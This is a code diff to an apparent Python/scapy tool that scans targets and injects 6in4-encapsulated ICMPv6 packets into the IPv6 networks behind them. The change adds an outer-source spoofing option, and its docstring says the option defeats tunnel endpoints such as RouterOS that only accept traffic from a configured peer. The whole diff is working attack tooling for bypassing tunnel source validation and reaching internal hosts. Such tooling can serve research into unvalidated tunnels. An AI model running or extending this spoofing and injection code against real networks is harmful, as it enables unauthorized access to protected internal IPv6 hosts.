@@ -50,17 +50,27 @@ sys.path.append("..")
 SIT_PROTO = 41
 
 
-def encapsulate(target_ip, inner_pkt, ttl=64):
+def encapsulate(target_ip, inner_pkt, ttl=64, outer_src=None):
     """Wrap an inner IPv6 packet in an outer IPv4 header addressed to ``target_ip``.
 
     ``inner_pkt`` is a scapy packet starting at the IPv6 layer. 6in4 has no shim
     header: the outer IPv4 header (``proto`` 41) is followed immediately by the
     inner IPv6 packet. Returns the full outer/inner packet, ready to ``send()``.
+
+    ``outer_src`` spoofs the outer IPv4 source. Endpoints that validate the
+    tunnel source (e.g. RouterOS, which decapsulates only from the configured
+    peer) ignore 6in4 from anyone else; setting ``outer_src`` to the configured
+    peer's address defeats that while the inner IPv6 source still routes the
+    reply back to us. Left unset, the kernel uses the interface address.
     """
-    return IP(dst=target_ip, ttl=ttl, proto=SIT_PROTO) / inner_pkt
+    outer = IP(dst=target_ip, ttl=ttl, proto=SIT_PROTO)
+    if outer_src is not None:
+        outer.src = outer_src
+    return outer / inner_pkt
 
 
-def build_icmpv6_probe(target_ip, inner_src, inner_dst, ident=None, seq=0):
+def build_icmpv6_probe(target_ip, inner_src, inner_dst, ident=None, seq=0,
+                       outer_src=None):
     """Craft a 6in4-encapsulated ICMPv6 echo request for scanning ``target_ip``.
 
     The inner packet is ``IPv6(src=inner_src, dst=inner_dst)/ICMPv6EchoRequest``.
@@ -72,7 +82,7 @@ def build_icmpv6_probe(target_ip, inner_src, inner_dst, ident=None, seq=0):
     if ident is None:
         ident = random.randint(0, 0xFFFF)
     inner = IPv6(src=inner_src, dst=inner_dst) / ICMPv6EchoRequest(id=ident, seq=seq)
-    pkt = encapsulate(target_ip, inner)
+    pkt = encapsulate(target_ip, inner, outer_src=outer_src)
     return pkt, ident
 
 
@@ -153,7 +163,7 @@ def _send(pkt, iface, count=1):
 
 
 def scan(target_ip, inner_targets, iface, inner_src=None, timeout=2.0,
-         progress=None):
+         progress=None, outer_src=None):
     """Test whether ``target_ip`` decapsulates unvalidated 6in4 and routes inward.
 
     For each inner IPv6 target send a 6in4-wrapped ICMPv6 echo and listen for the
@@ -176,7 +186,7 @@ def scan(target_ip, inner_targets, iface, inner_src=None, timeout=2.0,
 
     sent = []  # (inner_target, ident)
     for inner_dst in inner_targets:
-        pkt, ident = build_icmpv6_probe(target_ip, src, inner_dst)
+        pkt, ident = build_icmpv6_probe(target_ip, src, inner_dst, outer_src=outer_src)
         _send(pkt, iface, count=2)
         sent.append((inner_dst, ident))
 
@@ -227,7 +237,7 @@ def build_icmpv6_inner(inner_src, inner_dst, ident=None, seq=0, payload=b''):
 
 
 def inject(target_ip, inner_src, inner_dst, iface, count=3, interval=0.3,
-           listen=0.0, progress=None):
+           listen=0.0, progress=None, outer_src=None):
     """Inject a 6in4-encapsulated ICMPv6 echo into the IPv6 network behind ``target_ip``.
 
     Sends ``count`` encapsulated echo requests ``IPv6(inner_src -> inner_dst)`` to
@@ -251,7 +261,7 @@ def inject(target_ip, inner_src, inner_dst, iface, count=3, interval=0.3,
     sent = 0
     for seq in range(count):
         inner, _ = build_icmpv6_inner(inner_src, inner_dst, ident=ident, seq=seq)
-        pkt = encapsulate(target_ip, inner)
+        pkt = encapsulate(target_ip, inner, outer_src=outer_src)
         _send(pkt, iface, count=1)
         sent += 1
         if progress:
